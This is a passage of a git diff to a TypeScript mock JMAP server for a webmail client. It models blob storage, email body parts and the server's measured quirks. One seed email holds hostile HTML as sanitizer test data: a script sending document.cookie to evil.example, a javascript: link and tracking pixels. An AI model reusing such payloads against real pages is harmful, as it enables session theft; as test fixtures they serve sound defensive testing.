@@ -1,17 +1,40 @@
 /**
  * webmail 的 mock：让 /mail 下所有页面在 `npm run dev`（VITE_MOCK=true）下不接后端就能跑通。
  *
+ * 它是一个 axios adapter（进程内假服务器，网络面板里看不到请求），所以它**唯一的价值就是替真服务器说话**。
+ * 形状按 2026-10-19 在正常模式、完成 bootstrap、有真实邮箱账号的 Stalwart 0.16.26 上实测的结果演，
+ * 包括不合理的那部分（`parts:` 被静默忽略、`bodyValues` 恒空、提交级联字段一律被拒）。
+ * 此前有几条结论是在一台 bootstrap 中的坏实例上取的（它 `Email/query` 恒 `serverUnavailable`），
+ * 那些结论已作废； mock 若演一个「更友好」的服务器，开发态就会把真机上的失败盖住——这正是过去两轮的病根。
+ *
+ * 正文部件的模型与 create 校验在 ./mockserver/structure.ts（纯逻辑）；这里管状态与路由。
+ * 逐条实测形状的出处用 ①..⑪ 标注，与改动说明一一对应。
+ *
  * 覆盖：GET /mail/session、GET /mail/accounts、GET /mail/recipients、POST /mail/jmap、
  * POST /mail/blob/:accountId、GET /mail/blob/...、POST /maildomains/:id/check。
  * /maildomains 的列表由 pages/maildomain/maildomain.mock.ts 提供，这里**不重复注册**（固定路径先到先得）。
  * 收件人补全用 /mail/recipients（邮箱台账），不再借框架的 /users（那条要 user:list 权限）。
- *
- * 数据尽量贴近真实 JMAP 响应结构：list / notFound / state / queryState / position / total /
- * methodResponses / created / updated / destroyed / notCreated。
  */
 import { defineMock, genId, mockError } from '@/framework/request/mock'
-import type { Email, EmailAddress, Id, JmapRequest, JmapResponse, Mailbox, VacationResponse } from './api'
+import type { EmailAddress, Id, JmapRequest, JmapResponse, Mailbox, VacationResponse } from './api'
 import { hasKeyword, KW_SEEN } from './keywords'
+import {
+  bodySearchText,
+  container,
+  fileLeaf,
+  interpretBodyStructure,
+  jsonPart,
+  numberParts,
+  previewOf,
+  projectBodies,
+  textLeaf,
+  wireSize,
+  type BlobStore,
+  type BodyValueMap,
+  type StoredBlob,
+  type StoredPart,
+  type WireHeaders,
+} from './mockserver/structure'
 
 const ACCOUNT_ID = 'acct-nexmail-1'
 const BASE = '/api/v1'
@@ -49,6 +72,16 @@ class UnsupportedFilterError extends Error {
   }
 }
 
+/**
+ * ⑩+ `ifInState` 冲突是**方法层**错误：`["error",{type:"stateMismatch"}]`，
+ * 不是躺在 notCreated/notUpdated 里的对象级失败。mock 用这个异常让 dispatch 直接产出 problem。
+ */
+class StateMismatchError extends Error {
+  constructor() {
+    super('stateMismatch')
+  }
+}
+
 const MB = {
   inbox: 'mb-inbox',
   sent: 'mb-sent',
@@ -79,13 +112,183 @@ const people = {
   external: { name: 'Chen (外部)', email: 'chen@partner.example' } as EmailAddress,
 }
 
-interface MockEmail extends Email {
-  /** mock 内部用：正文部件与 bodyValues 一起维护 */
-  _textValue: string
-  _htmlValue: string
+/* ------------------------------ blob 存储 ------------------------------ */
+
+/**
+ * ⑤+⑨ 正文与附件的本体都存在这里，`download` 路由按 blobId 取它并返回**真的 Blob**。
+ * 客户端 api.ts 的 `fetchBlobRaw` 判的是 `data instanceof Blob`，adapter 若回 JSON 对象它就得到 null，
+ * 于是 mock 模式下阅读区没有正文——这条是 mock 能不能演通「按部件下载」的关隘。
+ */
+const blobMap = new Map<string, StoredBlob>()
+let blobSeq = 0
+
+/** blobId 长得像真机那样是不透明十六进制串，不是 `blob-<邮件id>-text` 这种可读串 */
+const newBlobId = (): string => {
+  blobSeq += 1
+  const base = BigInt(Date.now()) * 1024n + BigInt(blobSeq)
+  return base.toString(16).padStart(24, '0').slice(-24)
 }
 
-function email(o: {
+const blobStore: BlobStore = {
+  put: (bytes, type, name = null) => {
+    const blobId = newBlobId()
+    blobMap.set(blobId, { bytes, type, name })
+    return blobId
+  },
+  lookup: (blobId) => blobMap.get(blobId) ?? null,
+}
+
+const encoder = new TextEncoder()
+
+/** 小 PNG（1x1 红点，真实字节）：让内联图在 mock 下也能走完 data: URL 那条路 */
+const TINY_PNG = Uint8Array.from(
+  atob(
+    'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==',
+  )
+    .split('')
+    .map((c) => c.charCodeAt(0)),
+)
+
+/** 附件的占位字节：内容是真编的（【编造】），但 size 与 blobId 是真的，部件读回来才有意义 */
+const fillerBytes = (size: number): Uint8Array => new Uint8Array(Math.max(0, Math.floor(size)))
+
+/* ------------------------------ 邮件模型 ------------------------------ */
+
+/**
+ * 一封邮件在 mock 里「落库」的样子。
+ * `fields` 的键就是 JMAP 的属性名（回包时按请求的 properties 逐个取），
+ * 三个数组属性（textBody/htmlBody/attachments）由 structure 投映出来，不手写。
+ */
+interface MockEmail {
+  id: Id
+  fields: Record<string, unknown>
+  structure: StoredPart | null
+  textBody: StoredPart[]
+  htmlBody: StoredPart[]
+  attachmentParts: StoredPart[]
+  /** 只在算 size 时用（MIME 里的 boundary，客户端拿不到） */
+  boundary: string
+}
+
+const newBoundary = (): string => `--=_${newBlobId()}Stalwart`
+
+const mailboxIdsOf = (e: MockEmail): Record<Id, boolean> => (e.fields.mailboxIds as Record<Id, boolean> | undefined) ?? {}
+const keywordsOf = (e: MockEmail): Record<string, boolean> => (e.fields.keywords as Record<string, boolean> | undefined) ?? {}
+const receivedAtOf = (e: MockEmail): string => String(e.fields.receivedAt ?? '')
+/**
+ * 【实测 A11】`Email/set.update` 里改得动的只有 `keywords` 与 `mailboxIds`，
+ * 下面这些键逐个试过，一律 `notUpdated / invalidProperties`。
+ * 一次补丁里出现多个坏键时报哪一个**未观测**（只观测到 bodyStructure+bodyValues 时报 bodyStructure），
+ * 所以这张表的顺序就是 mock 的选取顺序：bodyStructure 必须排在 bodyValues 前面。
+ */
+const UPDATE_BLOCKED = [
+  'subject', 'sentAt', 'to', 'cc', 'bcc', 'from', 'replyTo', 'sender',
+  'inReplyTo', 'references', 'messageId', 'threadId', 'headers',
+  'bodyStructure', 'bodyValues', 'size', 'receivedAt', 'preview', 'hasAttachment',
+]
+
+const threadIdOf = (e: MockEmail): string => String(e.fields.threadId ?? e.id)
+
+const addrLine = (list: unknown): string =>
+  ((list as EmailAddress[] | undefined) ?? []).map((a) => (a.name ? `${a.name} <${a.email ?? ''}>` : `${a.email ?? ''}`)).join(', ')
+
+/** 头部是**由字段派生**的（【编造】细节：真机回的是原始报文头，这里只保证形状是 `Record<string, string[]>`） */
+function buildHeaders(e: MockEmail): Record<string, string[]> {
+  const f = e.fields
+  const list = (v: unknown): string[] => ((v as EmailAddress[] | undefined) ?? []).map((a) => (a.name ? `${a.name} <${a.email ?? ''}>` : `${a.email ?? ''}`))
+  return {
+    date: [receivedAtOf(e)],
+    from: list(f.from),
+    to: list(f.to),
+    cc: list(f.cc),
+    'message-id': (f.messageId as string[] | undefined) ?? [],
+    'in-reply-to': (f.inReplyTo as string[] | undefined) ?? [],
+    references: (f.references as string[] | undefined) ?? [],
+    subject: f.subject ? [String(f.subject)] : [],
+    'mime-version': ['1.0'],
+    'content-type': [String(e.structure?.type ?? 'text/plain')],
+  }
+}
+
+/** 结构变了就重算三个数组属性、size、preview、headers（所有写入路径都走这里） */
+function finalize(e: MockEmail): MockEmail {
+  const projected = projectBodies(e.structure)
+  e.textBody = projected.textBody
+  e.htmlBody = projected.htmlBody
+  e.attachmentParts = projected.attachments
+  const headers: WireHeaders = {
+    date: receivedAtOf(e),
+    from: addrLine(e.fields.from),
+    to: addrLine(e.fields.to),
+    subject: String(e.fields.subject ?? ''),
+    messageId: ((e.fields.messageId as string[] | undefined) ?? [''])[0].replace(/^<|>$/g, ''),
+    boundary: e.boundary,
+  }
+  e.fields.size = wireSize(e.structure, headers)
+  // ⑧ preview 是真属性：值是正文前缀纯文本，由服务器算好（不是 mock 自己造的假摘要）
+  e.fields.preview = previewOf(e.structure, blobStore)
+  e.fields.headers = buildHeaders(e)
+  return e
+}
+
+/**
+ * `Email/get` 的回包：只回被请求的属性。
+ * 【实测⑤】`bodyValues` 永远是**空 map**——三种取法（`fetchBodyValues:true`+1MB、不给 properties 走默认属性集、
+ * 显式只请求 textBody+bodyValues）都回 `{}`。正文只在各部件的 blobId 里，得逐个下载。
+ * 所以这里绝不再从 bodyValues 给值：给了就是替服务器说假话，会把「阅读区靠下载取正文」这条真路盖掉。
+ * 【实测⑧】默认属性集里含 `preview`。
+ */
+const DEFAULT_EMAIL_PROPS = [
+  'id', 'threadId', 'mailboxIds', 'messageId', 'inReplyTo', 'references',
+  'from', 'to', 'cc', 'bcc', 'sender', 'replyTo', 'subject', 'receivedAt', 'sentAt',
+  'size', 'keywords', 'preview', 'bodyStructure', 'textBody', 'htmlBody', 'attachments', 'bodyValues',
+]
+
+function emailJson(e: MockEmail, props: string[]): Record<string, unknown> {
+  const out: Record<string, unknown> = {}
+  for (const p of props) {
+    if (p === 'bodyStructure') {
+      // 【实测⑥】外层 multipart 的 partId 是 null
+      if (e.structure) out.bodyStructure = jsonPart(e.structure)
+      continue
+    }
+    if (p === 'textBody') {
+      out.textBody = e.textBody.map(jsonPart)
+      continue
+    }
+    if (p === 'htmlBody') {
+      out.htmlBody = e.htmlBody.map(jsonPart)
+      continue
+    }
+    if (p === 'attachments') {
+      // 【实测③】只有带 Content-Disposition 的部件才算附件
+      out.attachments = e.attachmentParts.map(jsonPart)
+      continue
+    }
+    if (p === 'bodyValues') {
+      out.bodyValues = {}
+      continue
+    }
+    if (p in e.fields) out[p] = e.fields[p]
+    else if (p === 'id') out.id = e.id
+  }
+  out.id = e.id
+  return out
+}
+
+/* ------------------------------ 种子数据 ------------------------------ */
+
+interface SeedAttachment {
+  type: string
+  name: string
+  size: number
+  /** 显式不给 disposition 时读回来就是 null（【实测③】）；默认按真机附件的样子给 attachment */
+  disposition?: string | null
+  cid?: string
+  png?: boolean
+}
+
+function seedEmail(o: {
   id: Id
   thread: Id
   box: Id
@@ -94,63 +297,82 @@ function email(o: {
   cc?: EmailAddress[]
   subject: string
   agoMin: number
-  text: string
-  html: string
+  /** 不给 text 就是「没有纯文本侧」；只给 html ⇒ 触发【实测⑦】 */
+  text?: string
+  html?: string
   seen?: boolean
   flagged?: boolean
   answered?: boolean
-  refs?: string[]
   inReplyTo?: string[]
-  attachments?: Array<{ blobId: string; type: string; name: string; size: number }>
-  inline?: Array<{ blobId: string; cid: string; type: string; name: string; size: number }>
+  refs?: string[]
+  attachments?: SeedAttachment[]
+  inline?: SeedAttachment[]
+  /** 【实测③】故意留一条只给 name、没写 disposition 的部件：它读回来 disposition 是 null 且不进 attachments */
+  bareParts?: SeedAttachment[]
 }): MockEmail {
   const at = iso(o.agoMin * 60_000)
-  const textPartId = `${o.id}-text`
-  const htmlPartId = `${o.id}-html`
-  const att = o.attachments ?? []
-  const inline = o.inline ?? []
-  return {
-    id: o.id,
-    threadId: o.thread,
-    mailboxIds: { [o.box]: true },
-    messageId: [`<${o.id}@nexmail.dev>`],
-    inReplyTo: o.inReplyTo ?? [],
-    references: o.refs ?? [],
-    from: [o.from],
-    to: o.to,
-    cc: o.cc ?? [],
-    subject: o.subject,
-    receivedAt: at,
-    sentAt: at,
-    size: o.text.length + o.html.length + att.reduce((s, a) => s + a.size, 0) + 512,
-    keywords: storedKeywords({ '\\Seen': o.seen !== false, '\\Flagged': !!o.flagged, ...(o.answered ? { '\\Answered': true } : {}) }),
-    textBody: [{ partId: textPartId, blobId: `blob-${o.id}-text`, size: o.text.length, type: 'text/plain' }],
-    htmlBody: [{ partId: htmlPartId, blobId: `blob-${o.id}-html`, size: o.html.length, type: 'text/html' }],
-    attachments: [...att, ...inline].map((a) => ({ ...a, cid: (a as { cid?: string }).cid ?? null })),
-    bodyStructure: {
-      blobId: '',
-      size: 0,
-      type: 'multipart/alternative',
-      partId: null,
-      subParts: [
-        { partId: textPartId, blobId: `blob-${o.id}-text`, size: o.text.length, type: 'text/plain' },
-        { partId: htmlPartId, blobId: `blob-${o.id}-html`, size: o.html.length, type: 'text/html' },
-        ...att.map((a) => ({ ...a, partId: `${o.id}-${a.blobId}` })),
-      ],
-    },
-    bodyValues: {
-      [textPartId]: { partId: textPartId, value: o.text },
-      [htmlPartId]: { partId: htmlPartId, value: o.html },
-    },
-    _textValue: o.text,
-    _htmlValue: o.html,
+  const leaves: StoredPart[] = []
+  if (o.text !== undefined) leaves.push(textLeaf('text/plain', o.text, blobStore))
+  if (o.html !== undefined) leaves.push(textLeaf('text/html', o.html, blobStore))
+  const filePart = (a: SeedAttachment, fallbackDisposition: string | null): StoredPart =>
+    fileLeaf(
+      {
+        bytes: a.png ? TINY_PNG : fillerBytes(a.size),
+        type: a.type,
+        name: a.name,
+        cid: a.cid,
+        disposition: a.disposition === undefined ? fallbackDisposition : a.disposition,
+      },
+      blobStore,
+    )
+  const files = [
+    ...(o.attachments ?? []).map((a) => filePart(a, 'attachment')),
+    ...(o.inline ?? []).map((a) => filePart(a, 'inline')),
+    ...(o.bareParts ?? []).map((a) => filePart(a, null)),
+  ]
+  const all = [...leaves, ...files]
+  let structure: StoredPart | null
+  if (all.length === 0) structure = null
+  else if (all.length === 1) structure = all[0]
+  else if (files.length === 0) structure = container('multipart/alternative', leaves)
+  else {
+    const inner: StoredPart = leaves.length === 1 ? leaves[0] : container('multipart/alternative', leaves)
+    structure = container('multipart/mixed', leaves.length ? [inner, ...files] : files)
   }
+  numberParts(structure)
+
+  const e: MockEmail = {
+    id: o.id,
+    boundary: newBoundary(),
+    structure,
+    textBody: [],
+    htmlBody: [],
+    attachmentParts: [],
+    fields: {
+      threadId: o.thread,
+      mailboxIds: { [o.box]: true },
+      messageId: [`<${o.id}@nexmail.dev>`],
+      inReplyTo: o.inReplyTo ?? [],
+      references: o.refs ?? [],
+      from: [o.from],
+      to: o.to,
+      cc: o.cc ?? [],
+      bcc: [],
+      sender: [],
+      replyTo: [],
+      subject: o.subject,
+      receivedAt: at,
+      sentAt: at,
+      keywords: storedKeywords({ '\\Seen': o.seen !== false, '\\Flagged': !!o.flagged, ...(o.answered ? { '\\Answered': true } : {}) }),
+    },
+  }
+  return finalize(e)
 }
 
 const TRACKING_PX = 'https://track.marketing.example/open?msg=7712&u=zhangwei'
 
 let emails: MockEmail[] = [
-  email({
+  seedEmail({
     id: 'em-1001',
     thread: 'th-9001',
     box: MB.inbox,
@@ -162,9 +384,9 @@ let emails: MockEmail[] = [
     seen: false,
     text: '张伟你好，\n\n附件是 Q1 的排期表，麻烦在周五前确认。\n\n—— 晓玲',
     html: '<p>张伟你好，</p><p>附件是 <b>Q1 的排期表</b>，麻烦在<b>周五前</b>确认。</p><p>—— 晓玲</p>',
-    attachments: [{ blobId: 'blob-q1-plan', type: 'application/vnd.openxmlformats-officedocument.spreadsheetml.sheet', name: 'Q1-plan.xlsx', size: 48_213 }],
+    attachments: [{ type: 'application/vnd.openxmlformats-officedocument.spreadsheetml.sheet', name: 'Q1-plan.xlsx', size: 48_213 }],
   }),
-  email({
+  seedEmail({
     id: 'em-1002',
     thread: 'th-9001',
     box: MB.inbox,
@@ -177,7 +399,7 @@ let emails: MockEmail[] = [
     text: '收到，我看下模块三的时间点。',
     html: '<div>收到，我看下模块三的时间点。</div><blockquote style="color:#666">晓玲 写道：附件是 Q1 的排期表……</blockquote>',
   }),
-  email({
+  seedEmail({
     id: 'em-1003',
     thread: 'th-9001',
     box: MB.inbox,
@@ -186,12 +408,13 @@ let emails: MockEmail[] = [
     subject: 'Re: Q1 版本排期确认',
     agoMin: 20,
     flagged: true,
+    answered: true,
     inReplyTo: ['<em-1002@nexmail.dev>'],
     refs: ['<em-1001@nexmail.dev>', '<em-1002@nexmail.dev>'],
     text: '模块三建议顺延一周，测试组人力不够。',
     html: '<p>模块三建议<b>顺延一周</b>，测试组人力不够。</p><img src="' + TRACKING_PX + '" alt="">',
   }),
-  email({
+  seedEmail({
     id: 'em-1004',
     thread: 'th-9002',
     box: MB.inbox,
@@ -200,13 +423,12 @@ let emails: MockEmail[] = [
     subject: 'Your JMAP server report (March)',
     agoMin: 130,
     seen: false,
-    text: 'Your server ran for 30 days without errors.\nView details at https://stalwart.example/report',
+    // 【实测⑦】整封只有一个 text/html 叶子部件：服务器会把同一个部件同时放进 textBody 和 htmlBody
     html:
       '<h2>Monthly report</h2><p>Your server ran for <span style="color:crimson">30 days</span> without errors.</p>' +
-      '<p><a href="https://stalwart.example/report">View details</a></p>' +
-      '<img src="https://cdn.marketing.example/logo.png" srcset="https://cdn.marketing.example/logo2x.png 2x" alt="logo">',
+      '<p><a href="https://stalwart.example/report">View details</a></p>',
   }),
-  email({
+  seedEmail({
     id: 'em-1005',
     thread: 'th-9003',
     box: MB.inbox,
@@ -215,12 +437,14 @@ let emails: MockEmail[] = [
     subject: '【推广】五分钟学会邮件自动化',
     agoMin: 200,
     seen: false,
-    text: '点击阅读完整版。',
+    // html-only（同上，触发【实测⑦】），并带一张内联图（显式 disposition:inline + cid 才会出头）
     html:
       '<div style="position:fixed;inset:0"><img src="' + TRACKING_PX + '" alt="px"><a href="javascript:alert(1)">立即查看</a></div>' +
+      '<img src="cid:banner1" alt="banner" width="160" height="160">' +
       '<iframe src="https://evil.example/track"></iframe><script>fetch("https://evil.example/steal?c="+document.cookie)</script>',
+    inline: [{ type: 'image/png', name: 'banner.png', size: TINY_PNG.length, cid: 'banner1', png: true }],
   }),
-  email({
+  seedEmail({
     id: 'em-1006',
     thread: 'th-9004',
     box: MB.projects,
@@ -230,9 +454,11 @@ let emails: MockEmail[] = [
     agoMin: 300,
     text: '下周二上午 10 点联调，麻烦准备测试账号。',
     html: '<p>下周二上午 10 点联调，麻烦准备<b>测试账号</b>。</p>',
-    attachments: [{ blobId: 'blob-api-doc', type: 'application/pdf', name: 'api-spec.pdf', size: 231_004 }],
+    attachments: [{ type: 'application/pdf', name: 'api-spec.pdf', size: 231_004 }],
+    // 【实测③】只给 name、没写 disposition 的部件：读回 disposition=null，也不进 attachments
+    bareParts: [{ type: 'application/octet-stream', name: 'notes.bin', size: 128 }],
   }),
-  email({
+  seedEmail({
     id: 'em-1007',
     thread: 'th-9004',
     box: MB.projects,
@@ -242,10 +468,10 @@ let emails: MockEmail[] = [
     agoMin: 320,
     inReplyTo: ['<em-1006@nexmail.dev>'],
     refs: ['<em-1006@nexmail.dev>'],
+    // 只给纯文本 ⇒ 阅读区走 text/plain 分支（不进 iframe）
     text: '测试账号我来准备。',
-    html: '<p>测试账号我来准备。</p>',
   }),
-  email({
+  seedEmail({
     id: 'em-1008',
     thread: 'th-9005',
     box: MB.inbox,
@@ -256,11 +482,11 @@ let emails: MockEmail[] = [
     text: '社区版每个邮箱只有一把口令：在后台「邮箱账号」页重置口令后，请在所有客户端里换成新口令。',
     html: '<p>社区版每个邮箱只有一把口令：在后台<b>「邮箱账号」</b>页重置口令后，请在所有客户端里换成新口令。</p>',
   }),
-  email({
+  seedEmail({
     id: 'em-1009',
     thread: 'th-9006',
     box: MB.inbox,
-    from: { name: '安全告警', email: 'norep...@alert' },
+    from: { name: '安全告警', email: 'noreply@alert.nexmail.dev' },
     to: [people.me],
     subject: '【告警】DKIM DNSKEY 解析超时',
     agoMin: 900,
@@ -268,7 +494,7 @@ let emails: MockEmail[] = [
     text: 'selector=mx 的 DKIM 记录在 5 秒内没有解析结果。',
     html: '<p>selector=<code>mx</code> 的 DKIM 记录在 5 秒内没有解析结果。</p>',
   }),
-  email({
+  seedEmail({
     id: 'em-1010',
     thread: 'th-9007',
     box: MB.inbox,
@@ -280,7 +506,7 @@ let emails: MockEmail[] = [
     text: '（无主题的一条留言）',
     html: '<p>（无主题的一条留言）</p>',
   }),
-  email({
+  seedEmail({
     id: 'em-2001',
     thread: 'th-8001',
     box: MB.sent,
@@ -290,9 +516,9 @@ let emails: MockEmail[] = [
     agoMin: 180,
     text: '材料见附件。',
     html: '<p>材料见附件。</p>',
-    attachments: [{ blobId: 'blob-review', type: 'application/pdf', name: 'review.pdf', size: 120_400 }],
+    attachments: [{ type: 'application/pdf', name: 'review.pdf', size: 120_400 }],
   }),
-  email({
+  seedEmail({
     id: 'em-2002',
     thread: 'th-8002',
     box: MB.sent,
@@ -305,7 +531,7 @@ let emails: MockEmail[] = [
     inReplyTo: ['<em-1006@nexmail.dev>'],
     refs: ['<em-1006@nexmail.dev>'],
   }),
-  email({
+  seedEmail({
     id: 'em-3001',
     thread: 'th-7001',
     box: MB.drafts,
@@ -317,7 +543,7 @@ let emails: MockEmail[] = [
     html: '<p>（还没写完）</p>',
     seen: true,
   }),
-  email({
+  seedEmail({
     id: 'em-4001',
     thread: 'th-6001',
     box: MB.trash,
@@ -328,7 +554,7 @@ let emails: MockEmail[] = [
     text: '已在垃圾邮件里',
     html: '<p>已在垃圾邮件里</p><img src="https://track.marketing.example/px.gif" alt="">',
   }),
-  email({
+  seedEmail({
     id: 'em-5001',
     thread: 'th-5001',
     box: MB.archive,
@@ -356,19 +582,8 @@ let stateSeq = 0
 const nextState = () => `s${(stateSeq += 1)}`
 let mailboxesState = nextState()
 let emailState = nextState()
-
-const strip = (e: MockEmail, props: string[]): Record<string, unknown> => {
-  const out: Record<string, unknown> = {}
-  for (const p of props) {
-    // 只回被请求的属性。`preview` 这种非规范名一律**不演**：实测 Stalwart 按规范把它忽略，
-    // mock 自己造一个摘要就会让「列表取正文」这条真路在开发态永远测不到（以前就在这里造）。
-    if (p in e) out[p] = (e as unknown as Record<string, unknown>)[p]
-  }
-  out.id = e.id
-  return out
-}
-
-const alive = (id: Id) => emails.find((e) => e.id === id)
+/** EmailSubmission 有自己的一条 state，不与 Email 共用 */
+let submissionState = nextState()
 
 /* ---------------------------- JMAP 方法分发 ---------------------------- */
 
@@ -376,7 +591,14 @@ function methodError(type: string, status = 400): Record<string, unknown> {
   return { type, status }
 }
 
-function dispatch(method: string, args: Record<string, unknown>): Record<string, unknown> {
+/**
+ * 同一次 HTTP 请求里的 creation-id 映射（`Email/set.create` 的别名 → 真实 id）。
+ * 只在**本批次**有效：JMAP 的 `#别名` 引用本来就只在一个 Request Object 内成立，
+ * 存成模块级全局会让「上一次请求的别名」被下一次误解析，mock 就成了真机做不到的样子。
+ */
+type Batch = Record<string, Id>
+
+function dispatch(method: string, args: Record<string, unknown>, batch: Batch): Record<string, unknown> {
   const accountId = String(args.accountId ?? ACCOUNT_ID)
   if (accountId !== ACCOUNT_ID) return methodError('urn:ietf:params:jmap:core:wouldNotBeDoableToString')
 
@@ -431,7 +653,7 @@ function dispatch(method: string, args: Record<string, unknown>): Record<string,
         mailboxesState = nextState()
       }
       if (ignoredTopLevel) {
-        return { accountId, oldState: mailboxesState, newState: mailboxesState, created: {}, updated: {}, destroyed: [], notCreated: {}, notDestroyed: [] }
+        return { accountId, oldState: mailboxesState, newState: mailboxesState, created: {}, updated: {}, destroyed: [], notCreated: {}, notDestroyed: {} }
       }
       const created: Record<string, unknown> = {}
       const create = args.create as Record<string, Record<string, unknown>> | undefined
@@ -443,20 +665,19 @@ function dispatch(method: string, args: Record<string, unknown>): Record<string,
         }
         mailboxesState = nextState()
       }
-      return { accountId, oldState: mailboxesState, newState: mailboxesState, created, updated: {}, notUpdated, destroyed: [], notCreated: {}, notDestroyed: [] }
+      return { accountId, oldState: mailboxesState, newState: mailboxesState, created, updated: {}, notUpdated, destroyed: [], notCreated: {}, notDestroyed: {} }
     }
     case 'Email/query': {
-      const res = queryEmails(args)
-      return res
+      return queryEmails(args)
     }
     case 'Email/queryChanges': {
       const res = queryEmails(args) as { ids: Id[]; queryState: string }
       return { accountId, oldQueryState: String(args.sinceQueryState ?? ''), newQueryState: res.queryState, removed: [], added: [], updated: [] }
     }
     case 'Email/get': {
-      const ids = (args.ids as Id[] | null) ?? []
-      const props = (args.properties as string[] | undefined) ?? []
-      const wantBody = args.fetchBodyValues !== false && args.fetchAllBodyValues !== false ? true : !!args.fetchAllBodyValues
+      // ids:null 按规范是「该账号全部」，mock 也一样，别演成「空列表」那种宽容
+      const ids = (args.ids as Id[] | null) ?? emails.map((e) => e.id)
+      const props = (args.properties as string[] | undefined) ?? DEFAULT_EMAIL_PROPS
       const list: Record<string, unknown>[] = []
       const notFound: Id[] = []
       for (const id of ids) {
@@ -465,23 +686,9 @@ function dispatch(method: string, args: Record<string, unknown>): Record<string,
           notFound.push(id)
           continue
         }
-        const obj = props.length ? strip(e, props) : strip(e, Object.keys(e).filter((k) => !k.startsWith('_')))
-        if (!wantBody) delete obj.bodyValues
-        else if (typeof args.maxBodyValueBytes === 'number') {
-          // 真机语义：`maxBodyValueBytes` 是「每个正文部件最多回这么多字节」，给 0 就是什么都不回。
-          // mock 原先完全不理这个参数，于是「读者拿不到正文」这一类错在开发态根本看不见
-          // （客户端默认就发过 0，见 jmap.ts 的 getEmails）。
-          const cap = Math.max(0, Math.floor(args.maxBodyValueBytes))
-          const bv = obj.bodyValues as Record<string, { partId?: string; value?: string }> | undefined
-          if (bv) {
-            const enc = new TextEncoder()
-            const dec = new TextDecoder('utf-8', { fatal: false })
-            const cut: Record<string, { partId?: string; value: string }> = {}
-            for (const [k, v] of Object.entries(bv)) cut[k] = { ...v, value: dec.decode(enc.encode(v.value ?? '').slice(0, cap)) }
-            obj.bodyValues = cut
-          }
-        }
-        list.push(obj)
+        // 【实测⑤】fetchBodyValues / maxBodyValueBytes 一律不理：真机三种取法都回空 map，
+        // 这里再按参数给值就是替服务器说谎。属性集合照客户端请求的回，bodyValues 恒为 {}。
+        list.push(emailJson(e, props))
       }
       return { accountId, using: args.using ?? [], state: emailState, list, notFound }
     }
@@ -489,14 +696,16 @@ function dispatch(method: string, args: Record<string, unknown>): Record<string,
       return { accountId, oldState: String(args.sinceState ?? emailState), newState: emailState, created: [], updated: [], destroyed: [] }
     }
     case 'Email/set': {
-      return setEmail(args, accountId)
+      return setEmail(args, accountId, batch)
     }
     case 'Thread/get': {
       const ids = (args.ids as Id[] | null) ?? []
       const list: Record<string, unknown>[] = []
       const notFound: Id[] = []
       for (const id of ids) {
-        const group = emails.filter((e) => e.threadId === id).sort((a, b) => Date.parse(a.receivedAt ?? '') - Date.parse(b.receivedAt ?? ''))
+        const group = emails
+          .filter((e) => threadIdOf(e) === id)
+          .sort((a, b) => Date.parse(receivedAtOf(a)) - Date.parse(receivedAtOf(b)))
         if (group.length === 0) notFound.push(id)
         else list.push({ id, emailIds: group.map((e) => e.id) })
       }
@@ -546,13 +755,13 @@ function dispatch(method: string, args: Record<string, unknown>): Record<string,
           updated[id] = null
         }
       }
-      return { accountId, oldState: mailboxesState, newState: nextState(), created, updated, destroyed: [], notCreated: {}, notUpdated, notDestroyed: [] }
+      return { accountId, oldState: mailboxesState, newState: nextState(), created, updated, destroyed: [], notCreated: {}, notUpdated, notDestroyed: {} }
     }
     case 'EmailSubmission/get': {
-      return { accountId, state: emailState, list: [], notFound: [] }
+      return submissionGet(args, accountId)
     }
     case 'EmailSubmission/set': {
-      return submissionSet(args, accountId)
+      return submissionSet(args, accountId, batch)
     }
     case 'Core/echo': {
       return args
@@ -564,12 +773,12 @@ function dispatch(method: string, args: Record<string, unknown>): Record<string,
 
 function refreshCounters() {
   for (const mb of mailboxes) {
-    const inBox = emails.filter((e) => e.mailboxIds?.[mb.id])
+    const inBox = emails.filter((e) => mailboxIdsOf(e)[mb.id])
     mb.totalEmails = inBox.length
-    mb.unreadEmails = inBox.filter((e) => !hasKeyword(e.keywords, KW_SEEN)).length
-    const threads = new Set(inBox.map((e) => e.threadId))
+    mb.unreadEmails = inBox.filter((e) => !hasKeyword(keywordsOf(e), KW_SEEN)).length
+    const threads = new Set(inBox.map(threadIdOf))
     mb.totalThreads = threads.size
-    mb.unreadThreads = new Set(inBox.filter((e) => !hasKeyword(e.keywords, KW_SEEN)).map((e) => e.threadId)).size
+    mb.unreadThreads = new Set(inBox.filter((e) => !hasKeyword(keywordsOf(e), KW_SEEN)).map(threadIdOf)).size
   }
 }
 
@@ -585,37 +794,40 @@ function queryEmails(args: Record<string, unknown>) {
     if (filter[bad] !== undefined) throw new UnsupportedFilterError(bad)
   }
 
-  let list = emails.filter((e) => (filter.inMailbox ? !!e.mailboxIds?.[String(filter.inMailbox)] : true))
+  let list = emails.filter((e) => (filter.inMailbox ? !!mailboxIdsOf(e)[String(filter.inMailbox)] : true))
   if (Array.isArray(filter.inMailboxOtherThan)) {
     const skip = new Set(filter.inMailboxOtherThan.map(String))
-    list = list.filter((e) => !Object.keys(e.mailboxIds ?? {}).some((k) => skip.has(k)))
+    list = list.filter((e) => !Object.keys(mailboxIdsOf(e)).some((k) => skip.has(k)))
   }
-  if (typeof filter.hasKeyword === 'string') list = list.filter((e) => hasKeyword(e.keywords, filter.hasKeyword as string))
-  if (typeof filter.notKeyword === 'string') list = list.filter((e) => !hasKeyword(e.keywords, filter.notKeyword as string))
-  if (filter.hasAttachment === true) list = list.filter((e) => (e.attachments ?? []).length > 0)
-  if (filter.hasAttachment === false) list = list.filter((e) => (e.attachments ?? []).length === 0)
-  if (filter.inThread) list = list.filter((e) => e.threadId === String(filter.inThread))
+  const wantKeyword = typeof filter.hasKeyword === 'string' ? filter.hasKeyword : null
+  if (wantKeyword !== null) list = list.filter((e) => hasKeyword(keywordsOf(e), wantKeyword))
+  const missKeyword = typeof filter.notKeyword === 'string' ? filter.notKeyword : null
+  if (missKeyword !== null) list = list.filter((e) => !hasKeyword(keywordsOf(e), missKeyword))
+  if (filter.hasAttachment === true) list = list.filter((e) => e.attachmentParts.length > 0)
+  if (filter.hasAttachment === false) list = list.filter((e) => e.attachmentParts.length === 0)
+  if (filter.inThread) list = list.filter((e) => threadIdOf(e) === String(filter.inThread))
   const kw = String(filter.text ?? filter.body ?? filter.subject ?? '').trim().toLowerCase()
   if (kw) {
